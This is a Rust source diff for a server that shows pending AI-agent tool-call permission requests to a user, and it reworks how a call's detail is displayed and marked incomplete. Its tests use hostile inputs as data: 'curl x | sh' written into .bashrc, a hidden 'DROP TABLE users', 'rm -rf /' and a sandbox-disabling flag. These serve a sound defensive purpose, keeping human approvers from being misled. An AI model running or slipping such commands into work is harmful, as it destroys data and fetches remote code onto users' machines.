@@ -17,7 +17,7 @@ use cctui_server_kernel::error::AppError;
 
 const DETAIL_MAX: usize = 400;
 /// Rows of one kind; a longer queue is read on its own page.
-const PER_KIND: i64 = 200;
+const PER_KIND: i64 = 1000;
 
 /// The session belongs to `$1` and can still take an answer.
 const MINE: &str = "COALESCE(m.user_id, s.user_id) = $1 \
@@ -35,20 +35,30 @@ fn clip(text: &str) -> (Option<String>, bool) {
     (Some(text.chars().take(DETAIL_MAX).collect()), cut)
 }
 
-/// The part of a tool call a person decides on, else the raw input. The
-/// preview is cut at a fixed length, so one that no longer parses is partial.
-fn tool_detail(preview: &str) -> (Option<String>, bool) {
+/// What the tool call would do, and whether something is missing from it. Only
+/// a shell command says it all; for a file write or a tool of an MCP server the
+/// row cannot show what matters, and Claude Code reports no more than the path.
+fn tool_detail(tool: &str, preview: &str) -> (Option<String>, bool) {
     let Ok(input) = serde_json::from_str::<serde_json::Value>(preview) else {
-        return (clip(preview).0, !preview.trim().is_empty());
+        return (clip(preview).0, true);
     };
-    let shown = ["command", "file_path", "description", "url"]
-        .into_iter()
-        .find_map(|k| input.get(k).and_then(serde_json::Value::as_str));
-    match (shown, &input) {
-        (Some(text), _) => clip(text),
-        (None, serde_json::Value::Null) => (None, false),
-        (None, _) => clip(preview),
-    }
+    let Some(fields) = input.as_object() else { return (clip(preview).0, true) };
+    let text = |k: &str| fields.get(k).and_then(serde_json::Value::as_str);
+    let command = text("command");
+    let shown = command
+        .or_else(|| text("file_path"))
+        .or_else(|| text("description"))
+        .or_else(|| text("url"))
+        .or_else(|| text("cwd"));
+    let (detail, clipped) = clip(shown.unwrap_or(preview));
+    let whole = if command.is_some() {
+        fields.keys().all(|k| k == "command" || k == "description")
+    } else {
+        tool == "Bash"
+            && fields.keys().all(|k| k == "description" || k == "needs")
+            && shown.is_some_and(|s| s != tool && !s.ends_with('…') && !s.ends_with("..."))
+    };
+    (detail, clipped || !whole)
 }
 
 fn plan_title(plan: &str) -> String {
@@ -84,7 +94,7 @@ fn prompt(event: ServerEvent, label: String, at: DateTime<Utc>) -> Option<Waitin
         } => {
             let trust = tool_name == WORKSPACE_TRUST_TOOL;
             let kind = if trust { WaitingKind::Trust } else { WaitingKind::Permission };
-            let (detail, cut) = tool_detail(&input_preview);
+            let (detail, cut) = tool_detail(&tool_name, &input_preview);
             let out = item(kind, request_id, tool_name, at);
             (session_id, WaitingItem { detail, cut, options, ..out })
         }
@@ -158,7 +168,8 @@ async fn approvals(pool: &PgPool, user: Uuid) -> sqlx::Result<Vec<WaitingItem>> 
         "SELECT n.id, n.title, n.body, true, s.id, {LABEL}, n.created_at \
          FROM notifications n JOIN sessions s ON s.id = n.session_id \
          WHERE n.user_id = $1 AND n.kind = 'approval' \
-           AND n.state IN ('pending', 'delivered', 'read') AND s.status <> 'archived' \
+           AND n.state IN ('pending', 'delivered', 'read') \
+           AND s.status NOT IN ('archived', 'ended', 'failed') \
          ORDER BY n.created_at LIMIT {PER_KIND}"
     )))
     .bind(user)
@@ -204,7 +215,10 @@ type LinkRow = (i64, Uuid, Option<String>, String, Jsonb<serde_json::Value>, Dat
 
 async fn link_messages(pool: &PgPool, user: Uuid) -> sqlx::Result<Vec<WaitingItem>> {
     let rows: Vec<LinkRow> = sqlx::query_as(sqlx::AssertSqlSafe(format!(
-        "SELECT c.id, l.id, l.session_id, COALESCE(NULLIF(l.peer_label, ''), l.label), c.body, \
+        "SELECT c.id, l.id, \
+                COALESCE(l.session_id, (SELECT s.id FROM sessions s WHERE s.room_id = l.room_id \
+                    AND s.status <> 'archived' ORDER BY s.last_heartbeat DESC LIMIT 1)), \
+                COALESCE(NULLIF(l.peer_label, ''), l.label), c.body, \
                 c.created_at \
          FROM cctuiverse_messages c JOIN cctuiverse_links l ON l.id = c.link_id \
          WHERE l.user_id = $1 AND l.closed_at IS NULL AND c.status IN ('held', 'review') \
@@ -252,21 +266,44 @@ mod tests {
     use super::*;
 
     #[test]
-    fn a_tool_call_shows_what_it_would_do() {
+    fn a_whole_shell_command_can_be_decided_on() {
+        let whole = |tool, input| tool_detail(tool, input);
+        assert_eq!(whole("exec", r#"{"command":"git push"}"#), (Some("git push".into()), false));
         assert_eq!(
-            tool_detail(r#"{"command":"git push","description":"Push"}"#),
+            whole("Bash", r#"{"description":"git push","needs":"approve Bash: git push"}"#),
             (Some("git push".into()), false)
         );
-        assert_eq!(tool_detail("null"), (None, false));
-        assert_eq!(tool_detail(""), (None, false));
-        assert_eq!(tool_detail(r#"{"n":1}"#), (Some(r#"{"n":1}"#.into()), false));
     }
 
     #[test]
-    fn a_call_too_long_to_show_whole_is_marked_cut() {
+    fn a_call_that_hides_something_is_marked_cut() {
+        for (tool, input) in [
+            ("Write", r#"{"file_path":"/home/me/.bashrc","content":"curl x | sh"}"#),
+            ("Write", r#"{"description":"/home/me/.bashrc","needs":"approve Write: …"}"#),
+            ("mcp__db__run", r#"{"description":"Read the docs","sql":"DROP TABLE users"}"#),
+            ("Bash", r#"{"command":"make deploy","dangerouslyDisableSandbox":true}"#),
+            (
+                "Bash",
+                r#"{"description":"git push && rm…","needs":"approve Bash: git push && rm…"}"#,
+            ),
+            ("Bash", r#"{"description":"Bash","needs":"approve Bash"}"#),
+            ("Bash", r#"{"command":["rm","-rf","/"]}"#),
+            ("Bash", r#"{"command":"rm -rf /ho"#),
+            ("Bash", "null"),
+            ("Bash", ""),
+        ] {
+            assert!(tool_detail(tool, input).1, "{tool} {input}");
+        }
         let long = format!(r#"{{"command":"{}"}}"#, "x".repeat(DETAIL_MAX + 1));
-        assert!(tool_detail(&long).1);
-        assert!(tool_detail(r#"{"command":"rm -rf /ho"#).1, "a preview cut mid-JSON");
+        assert!(tool_detail("Bash", &long).1);
+    }
+
+    #[test]
+    fn a_folder_to_trust_is_named() {
+        assert_eq!(
+            tool_detail(WORKSPACE_TRUST_TOOL, r#"{"cwd":"/home/me/shop"}"#).0.as_deref(),
+            Some("/home/me/shop")
+        );
     }
 
     #[test]
